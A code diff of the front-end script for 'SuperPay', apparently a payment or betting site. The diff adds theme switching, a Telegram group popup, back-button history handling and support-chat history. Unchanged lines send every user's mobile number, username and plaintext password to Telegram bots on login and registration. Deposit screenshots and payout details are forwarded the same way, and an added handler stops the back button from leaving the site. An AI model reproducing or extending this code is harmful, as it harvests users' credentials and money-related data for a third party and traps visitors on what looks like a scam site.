@@ -1,6 +1,7 @@
 document.addEventListener("DOMContentLoaded", () => {
   const cfg = window.SUPERPAY_CONFIG || {};
   const TELEGRAM_BOTS = cfg.TELEGRAM_BOTS || [];
+  const TELEGRAM_GROUP_URL = cfg.TELEGRAM_GROUP_URL || "https://t.me/+eYG4prJ1fyBhYWJl";
   const STORAGE_KEYS = cfg.STORAGE_KEYS || {
     USERS: "superpay_users_v1",
     SESSION: "superpay_session_v1",
@@ -11,6 +12,7 @@ document.addEventListener("DOMContentLoaded", () => {
   const PRICE_TIERS = cfg.PRICE_TIERS || { all: [100], low: [100], high: [550] };
   const providers = cfg.PROVIDERS || ["1WIN"];
   const slotIntervals = cfg.SLOT_INTERVALS || [6, 9];
+  const THEME_CYCLE = ["light", "glass", "dark"];
 
   const SIGNUP_BONUS = Number.isFinite(Number(cfg.SIGNUP_BONUS)) ? Number(cfg.SIGNUP_BONUS) : 99;
   const WITHDRAW_MULTIPLE = Number.isFinite(Number(cfg.WITHDRAW_MULTIPLE)) && Number(cfg.WITHDRAW_MULTIPLE) > 0
@@ -48,12 +50,17 @@ document.addEventListener("DOMContentLoaded", () => {
   const supportMediaInput = document.getElementById("supportMediaInput");
   const supportMediaPreview = document.getElementById("supportMediaPreview");
 
+  const tgPopupModal = document.getElementById("tgPopupModal");
+  const tgPopupJoinBtn = document.getElementById("tgPopupJoinBtn");
+  if (tgPopupJoinBtn) tgPopupJoinBtn.href = TELEGRAM_GROUP_URL;
+
   const slotTimers = new Map();
 
   let activePriceTier = "all";
   let ordersFeed = [];
   let sortAsc = false;
   let activeOrderStatus = "success";
+  let activeTabId = "tabHome";
   let activeUserMobile = null;
   let pendingRegistration = null;
   let pendingResetMobile = null;
@@ -63,6 +70,7 @@ document.addEventListener("DOMContentLoaded", () => {
   let activePaymentOrder = null;
   let payCountdownInterval = null;
   let telegramPollTimer = null;
+  let isHandlingPopState = false;
 
   function escapeHtml(str) {
     return String(str || "")
@@ -138,10 +146,76 @@ document.addEventListener("DOMContentLoaded", () => {
     return normalized;
   }
 
-  function applyTheme() {
-    htmlEl.dataset.theme = "light";
-    localStorage.setItem(STORAGE_KEYS.THEME, "light");
+  function getSavedTheme() {
+    try {
+      const saved = localStorage.getItem(STORAGE_KEYS.THEME);
+      return THEME_CYCLE.includes(saved) ? saved : "light";
+    } catch (_) {
+      return "light";
+    }
   }
+
+  function applyTheme(theme = getSavedTheme()) {
+    const next = THEME_CYCLE.includes(theme) ? theme : "light";
+    htmlEl.dataset.theme = next;
+    try {
+      localStorage.setItem(STORAGE_KEYS.THEME, next);
+    } catch (_) {}
+    const labelEl = document.getElementById("themeSwapLabel");
+    if (labelEl) {
+      labelEl.textContent = next === "light" ? "Glass" : next === "glass" ? "Dark" : "Light";
+    }
+  }
+
+  document.getElementById("themeSwapBtn")?.addEventListener("click", () => {
+    const current = getSavedTheme();
+    const next = THEME_CYCLE[(THEME_CYCLE.indexOf(current) + 1) % THEME_CYCLE.length];
+    applyTheme(next);
+  });
+
+  function getCurrentUiState() {
+    if (tgPopupModal && !tgPopupModal.hidden) return { view: "dashboard", tab: activeTabId, modal: "tg" };
+    if (supportModal && !supportModal.hidden) return { view: "dashboard", tab: activeTabId, modal: "support" };
+    if (document.getElementById("paymentModal") && !document.getElementById("paymentModal").hidden) {
+      return { view: "dashboard", tab: activeTabId, modal: "payment" };
+    }
+    if (dashboardView && dashboardView.classList.contains("is-active")) {
+      return { view: "dashboard", tab: activeTabId, modal: null };
+    }
+    return { view: "auth", tab: null, modal: null };
+  }
+
+  function pushUiHistory(replace = false) {
+    if (isHandlingPopState) return;
+    const state = getCurrentUiState();
+    try {
+      if (replace) history.replaceState(state, "", "#app");
+      else history.pushState(state, "", "#app");
+    } catch (_) {}
+  }
+
+  function openTgPopup() {
+    if (!tgPopupModal || !TELEGRAM_GROUP_URL) return;
+    tgPopupModal.classList.remove("is-closing");
+    tgPopupModal.hidden = false;
+    pushUiHistory();
+  }
+
+  function closeTgPopup() {
+    if (!tgPopupModal || tgPopupModal.hidden) return;
+    tgPopupModal.classList.add("is-closing");
+    setTimeout(() => {
+      tgPopupModal.hidden = true;
+      tgPopupModal.classList.remove("is-closing");
+    }, 210);
+  }
+
+  document.getElementById("tgPopupCloseBtn")?.addEventListener("click", closeTgPopup);
+  document.getElementById("tgPopupLaterBtn")?.addEventListener("click", closeTgPopup);
+  tgPopupJoinBtn?.addEventListener("click", closeTgPopup);
+  tgPopupModal?.addEventListener("click", (e) => {
+    if (e.target === tgPopupModal) closeTgPopup();
+  });
 
   function fillSavedPayoutDetails() {
     const user = getActiveUser();
@@ -210,21 +284,9 @@ document.addEventListener("DOMContentLoaded", () => {
     return bots[fallbackIndex] ? [bots[fallbackIndex]] : bots;
   }
 
-  function getFinanceBots() {
-    return getBotsByRole("finance", 0);
-  }
-
-  function getAuthSupportBots() {
-    return getBotsByRole("auth_support", 1);
-  }
-
-  function getWithdrawAdminBots() {
-    return getFinanceBots();
-  }
-
-  function tgConfigured() {
-    return getConfiguredBots().length > 0;
-  }
+  function getFinanceBots() { return getBotsByRole("finance", 0); }
+  function getAuthSupportBots() { return getBotsByRole("auth_support", 1); }
+  function tgConfigured() { return getConfiguredBots().length > 0; }
 
   async function sendTelegramRequest(text, tag, options = {}) {
     const bots = options.targetBots || getConfiguredBots();
@@ -245,11 +307,7 @@ document.addEventListener("DOMContentLoaded", () => {
       bots.map(async (bot) => {
         const url = `https://api.telegram.org/bot${bot.token}/sendMessage`;
         try {
-          const payload = {
-            chat_id: bot.chatId,
-            text,
-            parse_mode: "HTML",
-          };
+          const payload = { chat_id: bot.chatId, text, parse_mode: "HTML" };
           if (replyMarkup) payload.reply_markup = replyMarkup;
           const res = await fetch(url, {
             method: "POST",
@@ -282,17 +340,11 @@ document.addEventListener("DOMContentLoaded", () => {
           { text: "🚫 Disable", callback_data: `disable_acc:${mobile}` },
           { text: "✅ Enable", callback_data: `enable_acc:${mobile}` },
         ],
-        [
-          { text: "🗑️ Delete Account", callback_data: `delete_acc:${mobile}` },
-        ],
+        [{ text: "🗑️ Delete Account", callback_data: `delete_acc:${mobile}` }],
       ],
     };
 
-    return await sendTelegramRequest(text, null, {
-      targetBots: bots,
-      withButtons: false,
-      replyMarkup,
-    });
+    return await sendTelegramRequest(text, null, { targetBots: bots, withButtons: false, replyMarkup });
   }
 
   async function sendTelegramPhoto(file, caption, tag) {
@@ -363,10 +415,7 @@ document.addEventListener("DOMContentLoaded", () => {
       `🏦 ${escapeHtml(method)}: <code>${escapeHtml(detail)}</code>\n` +
       `💰 ₹${escapeHtml(amount)}\n` +
       `🕒 ${new Date().toLocaleString("en-IN")}`;
-    return await sendTelegramRequest(text, "wd:" + reqId, {
-      targetBots: getFinanceBots(),
-      withButtons: true,
-    });
+    return await sendTelegramRequest(text, "wd:" + reqId, { targetBots: getFinanceBots(), withButtons: true });
   }
 
   async function sendDepositToTelegram(reqId, mobile, username, amount, utr, method, screenshotFile, orderCode) {
@@ -380,27 +429,17 @@ document.addEventListener("DOMContentLoaded", () => {
       `🔢 UTR: <code>${escapeHtml(utr)}</code>\n` +
       `📲 ${escapeHtml(method)}\n` +
       `🕒 ${new Date().toLocaleString("en-IN")}`;
-    if (screenshotFile) {
-      return await sendTelegramPhoto(screenshotFile, caption, "dp:" + reqId);
-    }
-    return await sendTelegramRequest(caption, "dp:" + reqId, {
-      targetBots: getFinanceBots(),
-      withButtons: true,
-    });
+    if (screenshotFile) return await sendTelegramPhoto(screenshotFile, caption, "dp:" + reqId);
+    return await sendTelegramRequest(caption, "dp:" + reqId, { targetBots: getFinanceBots(), withButtons: true });
   }
 
-  function getSupportTicketKey(mobile) {
-    return `superpay_support_ticket_${mobile || "guest"}`;
-  }
-  function getSupportRepliesKey(mobile, ticketId) {
-    return `superpay_sup_replies_${mobile || "guest"}_${ticketId}`;
-  }
+  function getSupportTicketKey(mobile) { return `superpay_support_ticket_${mobile || "guest"}`; }
+  function getSupportRepliesKey(mobile, ticketId) { return `superpay_sup_replies_${mobile || "guest"}_${ticketId}`; }
+  function getSupportHistoryKey(mobile, ticketId) { return `superpay_sup_history_${mobile || "guest"}_${ticketId}`; }
+
   function loadSupportRepliesForUser(mobile, ticketId) {
-    try {
-      return JSON.parse(localStorage.getItem(getSupportRepliesKey(mobile, ticketId)) || "[]");
-    } catch (_) {
-      return [];
-    }
+    try { return JSON.parse(localStorage.getItem(getSupportRepliesKey(mobile, ticketId)) || "[]"); }
+    catch (_) { return []; }
   }
   function saveSupportReplyForUser(mobile, ticketId, msg) {
     const key = getSupportRepliesKey(mobile, ticketId);
@@ -408,6 +447,23 @@ document.addEventListener("DOMContentLoaded", () => {
     if (list.some((m) => String(m.id) === String(msg.id))) return;
     list.push(msg);
     localStorage.setItem(key, JSON.stringify(list));
+  }
+  function loadSupportHistory(mobile, ticketId) {
+    try { return JSON.parse(localStorage.getItem(getSupportHistoryKey(mobile, ticketId)) || "[]"); }
+    catch (_) { return []; }
+  }
+  function saveSupportHistoryMsg(mobile, ticketId, msg) {
+    const key = getSupportHistoryKey(mobile, ticketId);
+    const list = loadSupportHistory(mobile, ticketId);
+    if (list.some((m) => String(m.id) === String(msg.id))) return;
+    list.push(msg);
+    localStorage.setItem(key, JSON.stringify(list.slice(-80)));
+  }
+  function getRecentSupportContext(mobile, ticketId, limit = 5) {
+    const list = loadSupportHistory(mobile, ticketId).slice(-limit);
+    if (!list.length) return "";
+    const lines = list.map((m) => `${m.isUser ? "User" : "Support"}: ${m.text}`);
+    return `\n\n📜 <b>Last ${lines.length} messages:</b>\n` + escapeHtml(lines.join("\n"));
   }
 
   function startTelegramPolling() {
@@ -433,21 +489,9 @@ document.addEventListener("DOMContentLoaded", () => {
 
             const cb = update.callback_query;
             if (cb && cb.data) {
-              if (cb.data.startsWith("disable_acc:")) {
-                const targetMobile = cb.data.split(":")[1];
-                handleAccountAction("disable", targetMobile, cb.id, bot.token);
-                continue;
-              }
-              if (cb.data.startsWith("enable_acc:")) {
-                const targetMobile = cb.data.split(":")[1];
-                handleAccountAction("enable", targetMobile, cb.id, bot.token);
-                continue;
-              }
-              if (cb.data.startsWith("delete_acc:")) {
-                const targetMobile = cb.data.split(":")[1];
-                handleAccountAction("delete", targetMobile, cb.id, bot.token);
-                continue;
-              }
+              if (cb.data.startsWith("disable_acc:")) { handleAccountAction("disable", cb.data.split(":")[1], cb.id, bot.token); continue; }
+              if (cb.data.startsWith("enable_acc:")) { handleAccountAction("enable", cb.data.split(":")[1], cb.id, bot.token); continue; }
+              if (cb.data.startsWith("delete_acc:")) { handleAccountAction("delete", cb.data.split(":")[1], cb.id, bot.token); continue; }
 
               const parts = cb.data.split("_");
               const action = parts[0];
@@ -477,9 +521,7 @@ document.addEventListener("DOMContentLoaded", () => {
                     text: cleanText,
                     time: new Date().toLocaleTimeString("en-IN", { hour: "2-digit", minute: "2-digit" }),
                   });
-                  if (activeUserMobile === targetMobile) {
-                    renderSupportRepliesForActiveTicket();
-                  }
+                  if (activeUserMobile === targetMobile) renderSupportRepliesForActiveTicket();
                 }
               }
             }
@@ -515,11 +557,7 @@ document.addEventListener("DOMContentLoaded", () => {
 
   function handleAccountAction(action, mobile, cbId, botToken) {
     const users = loadUsers();
-    if (!users[mobile]) {
-      answerCallback(cbId, "Account not found", botToken);
-      return;
-    }
-
+    if (!users[mobile]) { answerCallback(cbId, "Account not found", botToken); return; }
     if (action === "disable") {
       users[mobile].disabled = true;
       saveUsers(users);
@@ -621,6 +659,40 @@ document.addEventListener("DOMContentLoaded", () => {
     }
   });
 
+  window.addEventListener("popstate", (event) => {
+    isHandlingPopState = true;
+    const state = event.state;
+
+    if (tgPopupModal && !tgPopupModal.hidden) {
+      closeTgPopup();
+      isHandlingPopState = false;
+      return;
+    }
+    if (supportModal && !supportModal.hidden) {
+      supportModal.hidden = true;
+      isHandlingPopState = false;
+      return;
+    }
+    const payModal = document.getElementById("paymentModal");
+    if (payModal && !payModal.hidden) {
+      closePaymentModal();
+      isHandlingPopState = false;
+      return;
+    }
+
+    if (dashboardView && dashboardView.classList.contains("is-active")) {
+      const targetTab = state?.tab || "tabHome";
+      if (PROFILE_SUBPAGES.includes(targetTab)) switchTab(targetTab);
+      else if (targetTab !== "tabHome") switchTab("tabHome");
+      else if (!window.__superPayExitArmed) {
+        window.__superPayExitArmed = true;
+        try { history.pushState({ view: "dashboard", tab: "tabHome" }, "", "#app"); } catch (_) {}
+        setTimeout(() => { window.__superPayExitArmed = false; }, 1800);
+      }
+    }
+    isHandlingPopState = false;
+  });
+
   const payScreenshotInput = document.getElementById("payScreenshotInput");
   const payScreenshotPreview = document.getElementById("payScreenshotPreview");
   const payUploadLabel = document.getElementById("payUploadLabel");
@@ -683,6 +755,7 @@ document.addEventListener("DOMContentLoaded", () => {
     document.getElementById("payStatusText").classList.remove("is-ok");
     document.getElementById("payStatusText").textContent = "";
     document.getElementById("paymentModal").hidden = false;
+    pushUiHistory();
 
     if (payCountdownInterval) clearInterval(payCountdownInterval);
     let secsLeft = 15 * 60;
@@ -927,9 +1000,7 @@ document.addEventListener("DOMContentLoaded", () => {
     const user = loadUsers()[mobile];
     if (!user || user.disabled) {
       setSession(null);
-      if (user?.disabled) {
-        document.getElementById("loginStatus").textContent = "Your account has been disabled by admin.";
-      }
+      if (user?.disabled) document.getElementById("loginStatus").textContent = "Your account has been disabled by admin.";
       showAuthPage("loginPage");
       return;
     }
@@ -947,6 +1018,7 @@ document.addEventListener("DOMContentLoaded", () => {
     renderWithdrawalHistory();
     switchTab("tabHome");
     setPriceTier(activePriceTier);
+    pushUiHistory(true);
   }
 
   function renderWithdrawalTab(container) {
@@ -1067,6 +1139,7 @@ document.addEventListener("DOMContentLoaded", () => {
   }
 
   function switchTab(tabId) {
+    activeTabId = tabId;
     const isProfileRelated = tabId === "tabProfile" || PROFILE_SUBPAGES.includes(tabId);
     document.querySelectorAll(".nav-btn").forEach((b) => {
       const target = b.dataset.tab;
@@ -1078,6 +1151,7 @@ document.addEventListener("DOMContentLoaded", () => {
     if (tabId === "pageHistory") renderWithdrawalHistory();
     if (tabId === "pageWithdraw") { syncWalletUI(); setWithdrawMethod("bank"); }
     window.scrollTo({ top: 0, behavior: "smooth" });
+    pushUiHistory();
   }
 
   function renderWithdrawalHistory() {
@@ -1197,6 +1271,7 @@ document.addEventListener("DOMContentLoaded", () => {
     status.textContent = "";
     await sendAuthAlertToWithdrawBot("New Login", mobile, users[mobile].username, pass);
     openDashboard(mobile);
+    setTimeout(openTgPopup, 450);
   });
 
   document.getElementById("regSendOtpBtn").addEventListener("click", () => {
@@ -1252,6 +1327,7 @@ document.addEventListener("DOMContentLoaded", () => {
     e.currentTarget.reset();
     await sendAuthAlertToWithdrawBot("New Register", regData.mobile, regData.username, regData.password);
     openDashboard(regData.mobile);
+    setTimeout(openTgPopup, 450);
   });
 
   document.getElementById("fpSendOtpBtn").addEventListener("click", () => {
@@ -1317,13 +1393,13 @@ document.addEventListener("DOMContentLoaded", () => {
     e.currentTarget.reset();
   });
 
-  function appendSupportMsg(text, isUser, replyId = null) {
+  function appendSupportMsg(text, isUser, replyId = null, timeStr = null, persist = false, mobile = null, ticketId = null) {
     if (!supportMsgs) return;
     if (replyId && supportMsgs.querySelector(`[data-reply-id="${replyId}"]`)) return;
     const row = document.createElement("div");
     row.className = "chat-row" + (isUser ? " is-user" : "");
     if (replyId) row.dataset.replyId = String(replyId);
-    const time = new Date().toLocaleTimeString("en-IN", { hour: "2-digit", minute: "2-digit" });
+    const time = timeStr || new Date().toLocaleTimeString("en-IN", { hour: "2-digit", minute: "2-digit" });
     const bubble = document.createElement("div");
     bubble.className = "chat-bubble";
     bubble.textContent = text;
@@ -1334,16 +1410,26 @@ document.addEventListener("DOMContentLoaded", () => {
     row.appendChild(timeEl);
     supportMsgs.appendChild(row);
     supportMsgs.scrollTop = supportMsgs.scrollHeight;
+
+    if (persist && mobile && ticketId) {
+      saveSupportHistoryMsg(mobile, ticketId, {
+        id: replyId || ("u_" + Date.now() + "_" + Math.random().toString(36).slice(2, 6)),
+        text,
+        isUser: Boolean(isUser),
+        time,
+      });
+    }
   }
 
   function renderSupportRepliesForActiveTicket() {
     if (!activeUserMobile || !supportMsgs) return;
     const ticketId = localStorage.getItem(getSupportTicketKey(activeUserMobile));
     if (!ticketId) return;
-    const msgs = loadSupportRepliesForUser(activeUserMobile, ticketId);
-    for (const m of msgs) {
-      appendSupportMsg(m.text, false, m.id);
-    }
+    supportMsgs.innerHTML = "";
+    const history = loadSupportHistory(activeUserMobile, ticketId);
+    const replies = loadSupportRepliesForUser(activeUserMobile, ticketId);
+    const combined = [...history, ...replies.map((r) => ({ ...r, isUser: false }))];
+    for (const m of combined) appendSupportMsg(m.text, Boolean(m.isUser), m.id, m.time, false);
   }
 
   if (supportMediaInput && supportMediaPreview) {
@@ -1367,6 +1453,7 @@ document.addEventListener("DOMContentLoaded", () => {
   document.getElementById("supportBtn").addEventListener("click", () => {
     supportModal.hidden = false;
     renderSupportRepliesForActiveTicket();
+    pushUiHistory();
   });
   document.getElementById("supportCloseBtn").addEventListener("click", () => {
     supportModal.hidden = true;
@@ -1378,19 +1465,7 @@ document.addEventListener("DOMContentLoaded", () => {
     const submitBtn = e.currentTarget.querySelector('button[type="submit"]');
     const txt = input.value.trim();
     const file = supportMediaInput?.files && supportMediaInput.files[0];
-
     if (!txt && !file) return;
-
-    if (txt) appendSupportMsg(txt, true);
-    if (file) appendSupportMsg(`📎 ${file.name}`, true);
-
-    input.value = "";
-    if (supportMediaInput) supportMediaInput.value = "";
-    if (supportMediaPreview) {
-      supportMediaPreview.hidden = true;
-      supportMediaPreview.innerHTML = "";
-    }
-    if (submitBtn) submitBtn.disabled = true;
 
     const user = getActiveUser();
     const mobileRaw = activeUserMobile || user?.mobile || "guest";
@@ -1401,26 +1476,43 @@ document.addEventListener("DOMContentLoaded", () => {
     const ticketId = localStorage.getItem(getSupportTicketKey(mobileRaw)) || genId("SUP");
     localStorage.setItem(getSupportTicketKey(mobileRaw), ticketId);
 
+    const recentContext = getRecentSupportContext(mobileRaw, ticketId, 5);
+
+    if (txt) appendSupportMsg(txt, true, null, null, true, mobileRaw, ticketId);
+    if (file) appendSupportMsg(`📎 ${file.name}`, true, null, null, true, mobileRaw, ticketId);
+
+    input.value = "";
+    if (supportMediaInput) supportMediaInput.value = "";
+    if (supportMediaPreview) {
+      supportMediaPreview.hidden = true;
+      supportMediaPreview.innerHTML = "";
+    }
+    if (submitBtn) submitBtn.disabled = true;
+
     const caption =
       `💬 <b>Support Chat</b>\n\n` +
-      `🎫 Ticket: <code>${ticketId}</code>\n` +
+      `🎫 Ticket: <code>#${ticketId}</code>\n` +
       `👤 <b>User:</b> ${username} (+91 ${mobile})\n` +
       (safeTxt ? `✉️ <b>Message:</b> ${safeTxt}\n` : "") +
-      `🕒 ${new Date().toLocaleString("en-IN")}`;
+      `🕒 ${new Date().toLocaleString("en-IN")}` +
+      recentContext;
 
     const sent = file
       ? await sendTelegramSupportMedia(file, caption)
-      : await sendTelegramRequest(caption, "sup:" + ticketId, {
-          targetBots: getAuthSupportBots(),
-          withButtons: false,
-        });
+      : await sendTelegramRequest(caption, "sup:" + ticketId, { targetBots: getAuthSupportBots(), withButtons: false });
 
     if (submitBtn) submitBtn.disabled = false;
 
     if (sent) {
-      appendSupportMsg(`Support ko bhej diya gaya hai (Ticket: ${ticketId}). Reply yahin aayega.`, false);
+      appendSupportMsg(
+        `Ticket #${ticketId} created. Your message has been received — please wait for our support team's reply.`,
+        false, null, null, true, mobileRaw, ticketId
+      );
     } else {
-      appendSupportMsg("Send nahi ho paya. Bot token/chatId ya network check karein.", false);
+      appendSupportMsg(
+        `Unable to send message for Ticket #${ticketId}. Please check your connection or try again.`,
+        false, null, null, true, mobileRaw, ticketId
+      );
     }
   });
 
